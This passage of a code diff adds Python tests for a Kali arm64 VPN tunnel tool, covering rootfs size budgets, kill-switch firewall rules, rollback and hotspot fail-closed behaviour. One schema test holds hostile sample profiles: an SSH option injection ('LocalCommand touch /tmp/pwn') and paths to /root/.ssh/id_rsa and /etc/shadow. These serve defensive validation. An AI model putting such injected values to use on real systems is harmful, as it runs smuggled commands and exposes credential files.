+            self.assertNotIn("WantedBy=", body, f"{unit.name} must not have WantedBy= (0.0 MiB idle RAM)")
+
+        build_sh = (REPO_ROOT / "build.sh").read_text(encoding="utf-8")
+        self.assertIn("redsocks.service", build_sh)
+        self.assertNotRegex(build_sh, r"ln\s+-s[^\n]*wants/cz-tunnel")
+
+        # ── Equivalent Baseline (6829c3d) vs. Candidate arm64 Rootfs Delta (R2-P2-9) ──
+        import gzip
+        import hashlib
+        import lzma
+
+        baseline_commit = "6829c3d"
+        pkg_re = CZ_MOD.re.compile(r"^[a-z0-9][a-z0-9.+-]*$")
+
+        def parse_build_sh_pkgs(text: str) -> set[str]:
+            pkgs: set[str] = set()
+            for m in CZ_MOD.re.finditer(r"--include=([^\s\"\\]+)", text):
+                for p in m.group(1).strip('"').split(","):
+                    if pkg_re.fullmatch(p.strip()):
+                        pkgs.add(p.strip())
+            in_apt = False
+            for ln in text.splitlines():
+                s = ln.strip()
+                if not in_apt:
+                    if "apt-get install" in s and not s.startswith("#"):
+                        in_apt = True
+                        parts = s.rstrip("\\").split()
+                        idx = parts.index("install") + 1
+                        skip_next = False
+                        for tok in parts[idx:]:
+                            if skip_next:
+                                skip_next = False
+                                continue
+                            if tok == "-o":
+                                skip_next = True
+                                continue
+                            if pkg_re.fullmatch(tok):
+                                pkgs.add(tok)
+                        if not s.endswith("\\"):
+                            in_apt = False
+                else:
+                    clean = s.split("#", 1)[0].strip()
+                    cont = clean.endswith("\\")
+                    skip_next = False
+                    for tok in clean.rstrip("\\").split():
+                        if skip_next:
+                            skip_next = False
+                            continue
+                        if tok == "-o":
+                            skip_next = True
+                            continue
+                        if pkg_re.fullmatch(tok):
+                            pkgs.add(tok)
+                    if not cont:
+                        in_apt = False
+            return pkgs
+
+        def parse_build_sh_scripts(text: str) -> list[str]:
+            m = CZ_MOD.re.search(
+                r"for s in (.*?);\s*do\s*\n\s*install -m 755 \"\$SCRIPT_DIR/scripts/\$s\"",
+                text,
+                CZ_MOD.re.S,
+            )
+            self.assertIsNotNone(m, "Could not parse installed scripts list from build.sh")
+            return [tok for tok in m.group(1).replace("\\\n", " ").split() if tok]
+
+        def parse_build_sh_systemd_units(text: str) -> list[str]:
+            return CZ_MOD.re.findall(r'install -m 644 "\$SCRIPT_DIR/overlays/systemd/([^"]+)"', text)
+
+        def parse_build_sh_shell_bins(text: str) -> list[str]:
+            m = CZ_MOD.re.search(r"local shell_bins=\(([^)]+)\)", text)
+            self.assertIsNotNone(m, "Could not parse shell_bins from build.sh")
+            return m.group(1).split()
+
+        # 1. Load exact arm64 package metadata from mmdebstrap rootfs + cached Kali/RPi arm64 indices
+        dpkg_status = REPO_ROOT / "work" / "rootfs" / "var" / "lib" / "dpkg" / "status"
+        indices_dir = REPO_ROOT / "cache" / "indices"
+        self.assertTrue(dpkg_status.is_file(), f"Missing arm64 minbase dpkg status: {dpkg_status}")
+        self.assertTrue(indices_dir.is_dir(), f"Missing cached Kali arm64 Packages indices: {indices_dir}")
+
+        pkg_db: dict[str, dict[str, str]] = {}
+        provides: dict[str, list[str]] = {}
+
+        def ingest_deb822(stream) -> None:
+            cur: dict[str, str] = {}
+            last_k: str | None = None
+            for line in stream:
+                if line == "\n":
+                    if "Package" in cur and cur.get("Architecture") in ("arm64", "all"):
+                        name = cur["Package"]
+                        pkg_db[name] = cur
+                        if "Provides" in cur:
+                            for pv in cur["Provides"].split(","):
+                                pvn = pv.strip().split()[0].split(":")[0]
+                                if pvn:
+                                    provides.setdefault(pvn, []).append(name)
+                    cur = {}
+                    last_k = None
+                elif line[0] in (" ", "\t") and last_k:
+                    cur[last_k] += " " + line.strip()
+                elif ":" in line:
+                    k, v = line.split(":", 1)
+                    cur[k.strip()] = v.strip()
+                    last_k = k.strip()
+            if "Package" in cur and cur.get("Architecture") in ("arm64", "all"):
+                pkg_db[cur["Package"]] = cur
+
+        with dpkg_status.open("rt", encoding="utf-8", errors="replace") as f_st:
+            ingest_deb822(f_st)
+        # Ingest smaller/older indices first and the latest full Kali Rolling arm64 index last
+        for idx_p in sorted(indices_dir.iterdir(), key=lambda p: (p.suffix == ".gz", p.stat().st_size)):
+            if idx_p.suffix not in (".gz", ".xz"):
+                continue
+            opener = lzma.open if idx_p.suffix == ".xz" else gzip.open
+            with opener(idx_p, "rt", encoding="utf-8", errors="replace") as f_idx:
+                ingest_deb822(f_idx)
+
+        minbase_pkgs = set(
+            subprocess.check_output(
+                ["dpkg-query", f"--admindir={dpkg_status.parent}", "-W", "-f=${Package}\n"],
+                text=True,
+            ).splitlines()
+        )
+        self.assertGreater(len(minbase_pkgs), 100)
+
+        base_build_sh = subprocess.check_output(
+            ["git", "-C", str(REPO_ROOT), "show", f"{baseline_commit}:build.sh"],
+            text=True,
+        )
+        base_seeds = minbase_pkgs | parse_build_sh_pkgs(base_build_sh)
+        cand_seeds = minbase_pkgs | parse_build_sh_pkgs(build_sh)
+
+        # Every added/changed seed MUST exist in the arm64 package index (never silently skip missing metadata!)
+        unchanged_contrib_seeds = {"realtek-rtl88xxau-dkms"}
+        for s_pkg in (cand_seeds - base_seeds) | (base_seeds - cand_seeds):
+            self.assertTrue(
+                s_pkg in pkg_db or s_pkg in provides,
+                f"Missing arm64 APT metadata for changed seed package: {s_pkg}",
+            )
+
+        def resolve_arm64_closure(seeds: set[str]) -> set[str]:
+            seen: set[str] = set()
+            queue = sorted(seeds)
+            while queue:
+                p = queue.pop().split(":")[0]
+                if p in seen:
+                    continue
+                real = p if p in pkg_db else (provides.get(p, [None])[0])
+                if not real:
+                    if p in unchanged_contrib_seeds and p in base_seeds and p in cand_seeds:
+                        continue
+                    self.fail(f"Missing arm64 APT metadata while resolving dependency {p!r}")
+                if real in seen:
+                    continue
+                seen.add(real)
+                meta = pkg_db[real]
+                self.assertTrue(
+                    meta.get("Installed-Size", "").isdigit(),
+                    f"Missing numeric Installed-Size metadata for arm64 package {real!r}",
+                )
+                for field in ("Pre-Depends", "Depends"):
+                    raw_dep = meta.get(field, "")
+                    if not raw_dep:
+                        continue
+                    for dep_group in raw_dep.split(","):
+                        alts = [a.strip().split()[0].split(":")[0] for a in dep_group.split("|") if a.strip()]
+                        if not alts:
+                            continue
+                        if any(a in seen or a in seeds for a in alts):
+                            chosen = next(a for a in alts if a in seen or a in seeds)
+                        else:
+                            chosen = next((a for a in alts if a in pkg_db or a in provides), alts[0])
+                        queue.append(chosen)
+            return seen
+
+        base_closure = resolve_arm64_closure(base_seeds)
+        cand_closure = resolve_arm64_closure(cand_seeds)
+        self.assertIn("libnftables1", base_closure, "Expected libnftables1 in baseline 6829c3d closure via dnsmasq-base")
+        inc_pkgs = sorted(cand_closure - base_closure)
+        self.assertEqual(
+            inc_pkgs,
+            ["libproxychains4", "nftables", "proxychains4", "redsocks", "wireguard-tools"],
+        )
+
+        # 2. Verify SHA-256 & arm64 architecture of every incremental .deb and both Cortex-A53 prebuilt-shell trees
+        deb_cache = REPO_ROOT / "work" / "tunnel-base-debs"
+        base_prebuilt = REPO_ROOT / "work" / "baseline-6829c3d-prebuilt-shell"
+        cand_prebuilt = REPO_ROOT / "work" / "prebuilt-shell"
+        self.assertTrue(base_prebuilt.is_dir(), f"Missing baseline Cortex-A53 prebuilt tree: {base_prebuilt}")
+        self.assertTrue(cand_prebuilt.is_dir(), f"Missing candidate Cortex-A53 prebuilt tree: {cand_prebuilt}")
+
+        def assert_aarch64_elf(path: Path) -> None:
+            hdr = path.read_bytes()[:20]
+            self.assertEqual(hdr[:4], b"\x7fELF", f"{path} is not an ELF binary")
+            e_machine = int.from_bytes(hdr[18:20], "little")
+            self.assertEqual(e_machine, 183, f"{path} is not EM_AARCH64 (got e_machine={e_machine})")
+
+        for elf_name in ("czctl", "kali-usb-deck", "cz-deck", "cz-term", "cz-qr-scan", "ov"):
+            assert_aarch64_elf(base_prebuilt / "bin" / elf_name)
+            assert_aarch64_elf(cand_prebuilt / "bin" / elf_name)
+        assert_aarch64_elf(cand_prebuilt / "bin" / "hev-socks5-tunnel")
+
+        inc_debs: list[Path] = []
+        apt_installed_kib = 0
+        for pkg in inc_pkgs:
+            meta = pkg_db[pkg]
+            apt_installed_kib += int(meta["Installed-Size"])
+            deb_p = deb_cache / Path(meta["Filename"]).name
+            self.assertTrue(deb_p.is_file(), f"Missing cached arm64 .deb for {pkg}: {deb_p}")
+            self.assertEqual(
+                hashlib.sha256(deb_p.read_bytes()).hexdigest(),
+                meta["SHA256"],
+                f"SHA-256 mismatch on cached arm64 .deb {deb_p.name}",
+            )
+            deb_arch = subprocess.check_output(["dpkg-deb", "-f", str(deb_p), "Architecture"], text=True).strip()
+            self.assertIn(deb_arch, ("arm64", "all"))
+            inc_debs.append(deb_p)
+
+        # 3. Stage equivalent baseline (6829c3d) and candidate arm64 rootfs trees & apply identical build.sh cleanup
+        def apply_stage_finalize_cleanup(mnt_root: Path) -> None:
+            for rel in ("var/lib/apt/lists", "var/cache/apt/archives", "var/cache/cz-build", "usr/src/cz-kali"):
+                target = mnt_root / rel
+                if target.exists():
+                    shutil.rmtree(target)
+            (mnt_root / "etc").mkdir(parents=True, exist_ok=True)
+            (mnt_root / "etc" / "resolv.conf").write_text("nameserver 1.1.1.1\n", encoding="utf-8")
+            (mnt_root / "etc" / "machine-id").write_text("uninitialized\n", encoding="utf-8")
+
+        def stage_equivalent_arm64_rootfs(
+            src_repo: Path,
+            prebuilt_dir: Path,
+            bsh_text: str,
+            debs_to_unpack: list[tuple[str, Path]],
+            out_root: Path,
+        ) -> None:
+            out_root.mkdir(parents=True, exist_ok=True)
+            info_dir = out_root / "var" / "lib" / "dpkg" / "info"
+            info_dir.mkdir(parents=True, exist_ok=True)
+            status_chunks: list[str] = []
+            for pkg_name, deb_file in debs_to_unpack:
+                subprocess.run(["dpkg-deb", "-x", str(deb_file), str(out_root)], check=True)
+                ctrl_tmp = out_root / f".ctrl-{pkg_name}"
+                subprocess.run(["dpkg-deb", "-e", str(deb_file), str(ctrl_tmp)], check=True)
+                for cf in sorted(ctrl_tmp.iterdir()):
+                    if cf.name == "control":
+                        status_chunks.append(cf.read_text(encoding="utf-8").strip() + "\nStatus: install ok installed\n")
+                    elif cf.is_file():
+                        shutil.copy2(cf, info_dir / f"{pkg_name}.{cf.name}")
+                shutil.rmtree(ctrl_tmp)
+            if status_chunks:
+                (out_root / "var" / "lib" / "dpkg" / "status.inc").write_text(
+                    "\n".join(status_chunks) + "\n",
+                    encoding="utf-8",
+                )
+
+            ov_rootfs = src_repo / "overlays" / "rootfs"
+            if ov_rootfs.is_dir():
+                shutil.copytree(ov_rootfs, out_root, symlinks=True, dirs_exist_ok=True)
+
+            (out_root / "etc" / "sudoers.d").mkdir(parents=True, exist_ok=True)
+            shutil.copy2(src_repo / "overlays" / "etc" / "sudoers.d" / "czctl-helpers", out_root / "etc" / "sudoers.d" / "czctl-helpers")
+            (out_root / "usr" / "bin").mkdir(parents=True, exist_ok=True)
+            (out_root / "usr" / "local" / "bin").mkdir(parents=True, exist_ok=True)
+            for s_name in parse_build_sh_scripts(bsh_text):
+                shutil.copy2(src_repo / "scripts" / s_name, out_root / "usr" / "bin" / s_name)
+                lp = out_root / "usr" / "local" / "bin" / s_name
+                lp.unlink(missing_ok=True)
+                os.symlink(f"../../bin/{s_name}", lp)
+            shutil.copy2(src_repo / "scripts" / "gpspipe", out_root / "usr" / "local" / "bin" / "gpspipe")
+
+            for sb in parse_build_sh_shell_bins(bsh_text):
+                shutil.copy2(prebuilt_dir / "bin" / sb, out_root / "usr" / "bin" / sb)
+                if sb.startswith("cz-"):
+                    lp = out_root / "usr" / "local" / "bin" / sb
+                    lp.unlink(missing_ok=True)
+                    os.symlink(f"../../bin/{sb}", lp)
+            (out_root / "usr" / "lib" / "cz-unleashed").mkdir(parents=True, exist_ok=True)
+            shutil.copy2(prebuilt_dir / "lib" / "cz-unleashed" / "panel", out_root / "usr" / "lib" / "cz-unleashed" / "panel")
+            shutil.copy2(prebuilt_dir / "lib" / "cz-unleashed" / "qemu-system-arm", out_root / "usr" / "lib" / "cz-unleashed" / "qemu-system-arm")
+            (out_root / "usr" / "bin" / "flipctl").unlink(missing_ok=True)
+            os.symlink("czctl", out_root / "usr" / "bin" / "flipctl")
+            (out_root / "usr" / "bin" / "cz-flipper-term").unlink(missing_ok=True)
+            os.symlink("cz-term", out_root / "usr" / "bin" / "cz-flipper-term")
+            (out_root / "usr" / "share" / "czctl" / "assets").mkdir(parents=True, exist_ok=True)
+            shutil.copytree(
+                prebuilt_dir / "share" / "czctl" / "assets" / "remote",
+                out_root / "usr" / "share" / "czctl" / "assets" / "remote",
+                symlinks=True,
+                dirs_exist_ok=True,
+            )
+            shutil.copytree(
+                prebuilt_dir / "share" / "czctl" / "apps",
+                out_root / "usr" / "share" / "czctl" / "apps",
+                symlinks=True,
+                dirs_exist_ok=True,
+            )
+            (out_root / "etc" / "systemd" / "system").mkdir(parents=True, exist_ok=True)
+            for u_name in parse_build_sh_systemd_units(bsh_text):
+                shutil.copy2(src_repo / "overlays" / "systemd" / u_name, out_root / "etc" / "systemd" / "system" / u_name)
+
+            apply_stage_finalize_cleanup(out_root)
+
+        def measure_rootfs_tree(root: Path) -> tuple[int, int]:
+            apparent = 0
+            ext4_blocks = 0
+            seen_inodes: set[tuple[int, int]] = set()
+            for dirpath, _dirnames, filenames in os.walk(root, followlinks=False):
+                for fname in filenames:
+                    fpath = Path(dirpath) / fname
+                    st = fpath.lstat()
+                    if os.path.islink(fpath):
+                        target_len = len(os.readlink(fpath).encode("utf-8"))
+                        apparent += target_len
+                        # ext4 stores symlinks >= 60 bytes in one 4 KiB block; fast symlinks inline in inode
+                        if target_len >= 60:
+                            ext4_blocks += 4096
+                    elif os.path.isfile(fpath):
+                        if st.st_nlink > 1:
+                            ikey = (st.st_dev, st.st_ino)
+                            if ikey in seen_inodes:
+                                continue
+                            seen_inodes.add(ikey)
+                        apparent += st.st_size
+                        ext4_blocks += ((st.st_size + 4095) // 4096) * 4096
+            return apparent, ext4_blocks
+
+        wt_dir = self.base / "wt-baseline-6829c3d"
+        subprocess.run(
+            ["git", "-C", str(REPO_ROOT), "worktree", "add", "--detach", str(wt_dir), baseline_commit],
+            check=True,
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+        )
+        try:
+            base_tree = self.base / "equiv-arm64-base"
+            cand_tree = self.base / "equiv-arm64-cand"
+            stage_equivalent_arm64_rootfs(wt_dir, base_prebuilt, base_build_sh, [], base_tree)
+            stage_equivalent_arm64_rootfs(
+                REPO_ROOT,
+                cand_prebuilt,
+                build_sh,
+                list(zip(inc_pkgs, inc_debs)),
+                cand_tree,
+            )
+            base_app, base_blk = measure_rootfs_tree(base_tree)
+            cand_app, cand_blk = measure_rootfs_tree(cand_tree)
+        finally:
+            subprocess.run(
+                ["git", "-C", str(REPO_ROOT), "worktree", "remove", "--force", str(wt_dir)],
+                check=False,
+                stdout=subprocess.DEVNULL,
+                stderr=subprocess.DEVNULL,
+            )
+
+        delta_apparent = cand_app - base_app
+        delta_ext4_4k = cand_blk - base_blk
+        budget_bytes = 5 * 1024 * 1024
+        self.assertGreater(delta_apparent, 1_500_000, f"Unexpectedly small arm64 rootfs delta: {delta_apparent}")
+        self.assertLess(
+            delta_apparent,
+            budget_bytes,
+            f"Apparent arm64 rootfs delta {delta_apparent:,} B ({delta_apparent / 1048576:.3f} MiB) exceeds 5 MiB",
+        )
+        self.assertLess(
+            delta_ext4_4k,
+            budget_bytes,
+            f"4KiB-aligned ext4 arm64 rootfs delta {delta_ext4_4k:,} B ({delta_ext4_4k / 1048576:.3f} MiB, "
+            f"APT Installed-Size {apt_installed_kib} KiB) exceeds 5 MiB",
+        )
+
+        # Verify OTA bundle & post-OTA completer include all new base packages and keep redsocks disabled
+        ota_sh = (REPO_ROOT / "scripts" / "build-ota-bundle.sh").read_text(encoding="utf-8")
+        deps_sh = (REPO_ROOT / "scripts" / "cz-desktop-deps").read_text(encoding="utf-8")
+        for req_pkg in ("nftables", "wireguard-tools", "proxychains4", "libproxychains4", "redsocks"):
+            self.assertIn(req_pkg, ota_sh)
+            self.assertIn(req_pkg, deps_sh)
+        self.assertIn("systemctl disable redsocks.service", ota_sh)
+        self.assertIn("systemctl disable redsocks.service", deps_sh)
+
+    # ── Code Review Regression Coverage (P0 #1-#4, P1 #5-#10, P2 #11-#16) ────
+
+    def test_p0_1_killswitch_hold_precedence_over_portal_grace(self) -> None:
+        self.run_cli(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "p01-wg",
+            "--storage",
+            "ephemeral",
+            stdin_text=self._sample_wg_conf(),
+        )
+        self.assertEqual(
+            self.run_cli("up", "--scene", "shield", "--profile", "p01-wg", "--storage", "ephemeral").returncode,
+            0,
+        )
+        self.assertEqual(self.run_cli("status", "--badge").stdout.strip(), "WG")
+        self.assertEqual(self.run_cli("portal-grace", "--seconds", "120").returncode, 0)
+        self.assertEqual(self.run_cli("status", "--badge").stdout.strip(), "PORTAL")
+
+        # Transition: Portal grace -> Down with --keep-killswitch MUST enforce physical egress & DNS block!
+        r_kill = self.run_cli("down", "--keep-killswitch")
+        self.assertEqual(r_kill.returncode, 0, r_kill.stderr)
+        self.assertEqual(self.run_cli("status", "--badge").stdout.strip(), "KILL")
+
+        st = json.loads(self.run_cli("status", "--json").stdout)
+        self.assertEqual(st["status"], "killswitch-hold")
+        self.assertIsNone(st["portal_grace_until"])
+        self.assertEqual(st["switches"]["dns"], "tunnel-strict")
+
+        nft_txt = (self.run_dir / "nftables.conf").read_text(encoding="utf-8")
+        out_rules = CZ_MOD.extract_nft_chain_rules(nft_txt, "output_guard")
+        self.assertTrue(any('oifname { "lo", "usb0" } accept' in r for r in out_rules), out_rules)
+        self.assertTrue(any("ip daddr 10.55.0.0/24 accept" in r for r in out_rules), out_rules)
+        self.assertTrue(any("dport { 53, 853 } drop" in r for r in out_rules), out_rules)
+        self.assertTrue(
+            any('oifname { "wlan*", "wlx*", "lan*", "eth*", "en*", "ppp*", "wwan*" } drop' in r for r in out_rules),
+            out_rules,
+        )
+        fwd_rules = CZ_MOD.extract_nft_chain_rules(nft_txt, "forward_guard")
+        self.assertTrue(any("drop" in r for r in fwd_rules), fwd_rules)
+        self.run_cli("down")
+
+    def test_p0_2_transactional_scene_switching_preflight_and_mid_activation_rollback(self) -> None:
+        stub_resolv = self.base / "stub-resolv.conf"
+        stub_resolv.write_text("nameserver 127.0.0.53\n", encoding="utf-8")
+        fake_resolv = self.base / "etc-resolv.conf"
+        os.symlink("stub-resolv.conf", fake_resolv)
+        extra = {"CZ_TUNNEL_RESOLV_CONF": str(fake_resolv)}
+
+        self.run_cli(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "good-wg",
+            "--storage",
+            "persistent",
+            stdin_text=self._sample_wg_conf(),
+            extra_env=extra,
+        )
+        self.assertEqual(self.run_cli("up", "--scene", "shield", "--profile", "good-wg", extra_env=extra).returncode, 0)
+        self.assertEqual(self.run_cli("status", "--badge", extra_env=extra).stdout.strip(), "WG")
+        self.assertFalse(os.path.islink(fake_resolv))
+        self.assertEqual(stub_resolv.read_text(encoding="utf-8"), "nameserver 127.0.0.53\n")
+
+        # 1. Preflight failures (missing profile, incompatible override, missing Extra binary) must leave Shield WG untouched
+        for bad_args, bad_env in [
+            (("up", "--scene", "shield", "--profile", "does-not-exist"), extra),
+            (("up", "--scene", "shield", "--profile", "good-wg", "--scope", "env-only"), extra),
+            (
+                ("up", "--scene", "shield", "--engine", "sing-box", "--upstream", "socks5://198.51.100.2:1080"),
+                {**extra, "CZ_TUNNEL_BIN_SING_BOX": "/nonexistent/sing-box"},
+            ),
+        ]:
+            r_bad = self.run_cli(*bad_args, extra_env=bad_env)
+            self.assertNotEqual(r_bad.returncode, 0)
+            self.assertEqual(self.run_cli("status", "--badge", extra_env=extra).stdout.strip(), "WG")
+            nft_now = (self.run_dir / "nftables.conf").read_text(encoding="utf-8")
+            self.assertIn("ip daddr 203.0.113.55 udp dport 51820 accept", nft_now)
+            self.assertIn('oifname { "wlan*", "wlx*", "lan*", "eth*", "en*", "ppp*", "wwan*" } drop', nft_now)
+
+        # 2. Mid-activation worker failure AFTER tearing down good-wg must roll back and restore good-wg!
+        r_mid = self.run_cli(
+            "up",
+            "--scene",
+            "shield",
+            "--engine",
+            "hev",
+            "--upstream",
+            "socks5://198.51.100.77:1080",
+            extra_env={**extra, "CZ_TUNNEL_FAKE_FAIL_UNITS": "cz-tunnel-hev@shield.service"},
+        )
+        self.assertNotEqual(r_mid.returncode, 0)
+        self.assertEqual(self.run_cli("status", "--badge", extra_env=extra).stdout.strip(), "WG")
+        st_restored = json.loads(self.run_cli("status", "--json", extra_env=extra).stdout)
+        self.assertTrue(st_restored["active"])
+        self.assertEqual(st_restored["profile"], "good-wg")
+        nft_restored = (self.run_dir / "nftables.conf").read_text(encoding="utf-8")
+        self.assertIn("ip daddr 203.0.113.55 udp dport 51820 accept", nft_restored)
+        self.assertIn("nameserver 1.1.1.1", fake_resolv.read_text(encoding="utf-8"))
+
+        # 3. Tear down to OFF -> symlinked resolv.conf must be restored as an actual symlink (P2-11)
+        self.assertEqual(self.run_cli("down", extra_env=extra).returncode, 0)
+        self.assertTrue(os.path.islink(fake_resolv))
+        self.assertEqual(os.readlink(fake_resolv), "stub-resolv.conf")
+
+        # 4. Mid-activation failure from OFF after wg0 + routing + resolv.conf were acquired -> rolls back to OFF + symlink
+        r_from_off = self.run_cli(
+            "up",
+            "--scene",
+            "shield",
+            "--profile",
+            "good-wg",
+            extra_env={**extra, "CZ_TUNNEL_FAKE_NET_FAIL_MATCH": "nft -f"},
+        )
+        self.assertNotEqual(r_from_off.returncode, 0)
+        self.assertEqual(self.run_cli("status", "--badge", extra_env=extra).stdout.strip(), "")
+        self.assertTrue(os.path.islink(fake_resolv))
+        self.assertEqual(os.readlink(fake_resolv), "stub-resolv.conf")
+
+    def test_p0_3_travel_router_and_cz_share_fail_closed_both_directions(self) -> None:
+        share_run = self.base / "run-cz-share"
+        share_conf = self.base / "cz-share.conf"
+        (self.sys_net / "wlan0").mkdir()
+        nm_state_dir = self.base / "mock-nm"
+        nm_state_dir.mkdir()
+        wifi_radio_file = nm_state_dir / "wifi_radio"
+        wifi_radio_file.write_text("enabled\n", encoding="utf-8")
+        con_up_file = nm_state_dir / "con_active"
+
+        fake_bin = self.base / "fake-share-bin"
+        fake_bin.mkdir()
+        mock_nmcli = fake_bin / "nmcli"
+        mock_nmcli.write_text(
+            "#!/bin/sh\n"
+            f'RADIO_FILE="{wifi_radio_file}"\n'
+            f'CON_FILE="{con_up_file}"\n'
+            'case "$*" in\n'
+            '  "radio wifi") cat "$RADIO_FILE"; exit 0 ;;\n'
+            '  *"connection add"*) exit 0 ;;\n'
+            '  *"connection up cz-share"*) touch "$CON_FILE"; exit 0 ;;\n'
+            '  *"connection delete cz-share"*) rm -f "$CON_FILE"; exit 0 ;;\n'
+            '  *"connection show cz-share"*)\n'
+            '    if [ -f "$CON_FILE" ]; then echo "activated"; exit 0; else exit 1; fi ;;\n'
+            '  *) exit 0 ;;\n'
+            'esac\n',
+            encoding="utf-8",
+        )
+        mock_nmcli.chmod(0o755)
+        for stub in ("iw", "logger"):
+            sp = fake_bin / stub
+            sp.write_text("#!/bin/sh\nexit 0\n", encoding="utf-8")
+            sp.chmod(0o755)
+
+        cz_tunnel_wrap = fake_bin / "cz-tunnel-wrap"
+        cz_tunnel_wrap.write_text(
+            f'#!/bin/sh\nexec python3 "{CZ_TUNNEL_BIN}" "$@"\n',
+            encoding="utf-8",
+        )
+        cz_tunnel_wrap.chmod(0o755)
+
+        cz_share_script = REPO_ROOT / "scripts" / "cz-share"
+        share_env = self.env(
+            {
+                "PATH": f"{fake_bin}:{os.environ.get('PATH', '')}",
+                "CZ_SHARE_SANDBOX": "1",
+                "CZ_SHARE_RUN_DIR": str(share_run),
+                "CZ_SHARE_CONF_FILE": str(share_conf),
+                "CZ_SHARE_STATE_FILE": str(share_run / "state"),
+                "CZ_SHARE_SYS_NET": str(self.sys_net),
+                "CZ_SHARE_BIN": str(cz_share_script),
+                "CZ_TUNNEL_BIN": str(cz_tunnel_wrap),
+                "CZ_TUNNEL_STATE_FILE": str(self.run_dir / "state.json"),
+            }
+        )
+
+        # 1. Select nonexistent tunneled uplink while sharing is OFF -> starting hotspot MUST fail closed!
+        r_set_bad = subprocess.run(
+            ["bash", str(cz_share_script), "set-uplink", "missing-vpn"],
+            env=share_env,
+            capture_output=True,
+            text=True,
+            check=False,
+        )
+        self.assertEqual(r_set_bad.returncode, 0)
+        r_hs_bad = subprocess.run(
+            ["bash", str(cz_share_script), "hotspot"],
+            env=share_env,
+            capture_output=True,
+            text=True,
+            check=False,
+        )
+        self.assertNotEqual(r_hs_bad.returncode, 0)
+        self.assertFalse(con_up_file.exists(), "Hotspot AP must never start when tunneled uplink fails!")
+        st_txt = (share_run / "state").read_text(encoding="utf-8")
+        self.assertIn("MODE=off", st_txt)
+        self.assertIn("REASON=tunnel-failed", st_txt)
+
+        # 2. Explicit Direct selection starts hotspot; switching an active Direct hotspot to a broken profile stops sharing!
+        subprocess.run(["bash", str(cz_share_script), "set-uplink", "direct"], env=share_env, check=True)
+        r_hs_dir = subprocess.run(
+            ["bash", str(cz_share_script), "hotspot"],
+            env=share_env,
+            capture_output=True,
+            text=True,
+            check=False,
+        )
+        self.assertEqual(r_hs_dir.returncode, 0, r_hs_dir.stderr)
+        self.assertTrue(con_up_file.exists())
+
+        r_sw_bad = subprocess.run(
+            ["bash", str(cz_share_script), "set-uplink", "missing-vpn"],
+            env=share_env,
+            capture_output=True,
+            text=True,
+            check=False,
+        )
+        self.assertNotEqual(r_sw_bad.returncode, 0)
+        self.assertFalse(con_up_file.exists(), "Direct hotspot must shut down when selected tunneled uplink fails!")
+        self.assertIn("REASON=tunnel-failed", (share_run / "state").read_text(encoding="utf-8"))
+
+        # 3. Valid tunneled uplink succeeds end-to-end
+        subprocess.run(
+            ["python3", str(CZ_TUNNEL_BIN), "import", "--from", "stdin", "--name", "ok-wg", "--storage", "ephemeral"],
+            env=share_env,
+            input=self._sample_wg_conf(),
+            text=True,
+            check=True,
+        )
+        subprocess.run(["bash", str(cz_share_script), "set-uplink", "ok-wg"], env=share_env, check=True)
+        r_hs_ok = subprocess.run(
+            ["bash", str(cz_share_script), "hotspot"],
+            env=share_env,
+            capture_output=True,
+            text=True,
+            check=False,
+        )
+        self.assertEqual(r_hs_ok.returncode, 0, r_hs_ok.stderr)
+        self.assertTrue(con_up_file.exists())
+        self.assertEqual(
+            subprocess.run(
+                ["python3", str(CZ_TUNNEL_BIN), "status", "--badge"],
+                env=share_env,
+                capture_output=True,
+                text=True,
+                check=True,
+            ).stdout.strip(),
+            "GW",
+        )
+        subprocess.run(["bash", str(cz_share_script), "off"], env=share_env, check=True)
+
+        # 4. Reverse path: cz-tunnel up --scene travel-router fails and rolls back when cz-share fails (Wi-Fi off)
+        wifi_radio_file.write_text("disabled\n", encoding="utf-8")
+        r_rev_fail = subprocess.run(
+            ["python3", str(CZ_TUNNEL_BIN), "up", "--scene", "travel-router", "--profile", "ok-wg"],
+            env=share_env,
+            capture_output=True,
+            text=True,
+            check=False,
+        )
+        self.assertNotEqual(r_rev_fail.returncode, 0)
+        rev_st = json.loads(
+            subprocess.run(
+                ["python3", str(CZ_TUNNEL_BIN), "status", "--json"],
+                env=share_env,
+                capture_output=True,
+                text=True,
+                check=True,
+            ).stdout
+        )
+        self.assertFalse(rev_st["active"])
+        self.assertEqual(rev_st["status"], "off")
+
+    def test_p0_4_strict_profile_schemas_reject_untrusted_fields_and_injections(self) -> None:
+        bad_profiles = [
+            {"name": "p1", "engine": "hev", "upstream": "socks5://10.55.0.2:1080", "unexpected_field": "evil"},
+            {
+                "name": "p2",
+                "engine": "ssh",
+                "ssh": {"host": "198.51.100.5", "port": 22, "identity_file": "/root/.ssh/id_rsa"},
+            },
+            {
+                "name": "p3",
+                "engine": "ssh",
+                "ssh": {
+                    "host": "198.51.100.5",
+                    "port": 22,
+                    "remote_forwards": ["2222 127.0.0.1:22\n    LocalCommand touch /tmp/pwn"],
+                },
+            },
+            {
+                "name": "p4",
+                "engine": "sing-box",
+                "singbox_outbound": {
+                    "type": "trojan",
+                    "server": "example.com",
+                    "server_port": 443,
+                    "password": "secret",
+                    "tls": {"enabled": True, "certificate_path": "/etc/shadow"},
+                },
+            },
+            {
+                "name": "p5",
+                "engine": "wg",
+                "wg_setconf": "[Interface]\nPrivateKey = NOT_A_32_BYTE_KEY\n[Peer]\nPublicKey = BBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBB=\nAllowedIPs = 0.0.0.0/0\n",
+            },
+        ]
+        for payload in bad_profiles:
+            r = self.run_cli("import", "--from", "stdin", "--storage", "ephemeral", stdin_text=json.dumps(payload))
+            self.assertNotEqual(r.returncode, 0, f"Should have rejected untrusted profile: {payload}")
+
+        # Even if a root/privileged file on disk is tampered with after import, load_profile re-validates on `up`
+        pdir = self.run_dir / "profiles"
+        pdir.mkdir(parents=True, exist_ok=True)
+        tampered = pdir / "tampered.json"
+        tampered.write_text(
+            json.dumps(
+                {
+                    "schema": 1,
+                    "name": "tampered",
+                    "engine": "ssh",
+                    "scene": "surgical",
+                    "ssh": {"host": "198.51.100.8", "port": 22, "identity_file": "/etc/shadow"},
+                }
+            ),
+            encoding="utf-8",
+        )
+        r_tampered = self.run_cli("up", "--scene", "surgical", "--profile", "tampered")
+        self.assertNotEqual(r_tampered.returncode, 0)
+
+    def test_p1_6_portal_grace_expires_across_usb_wait_lan_and_watcher_failure_rolls_back(self) -> None:
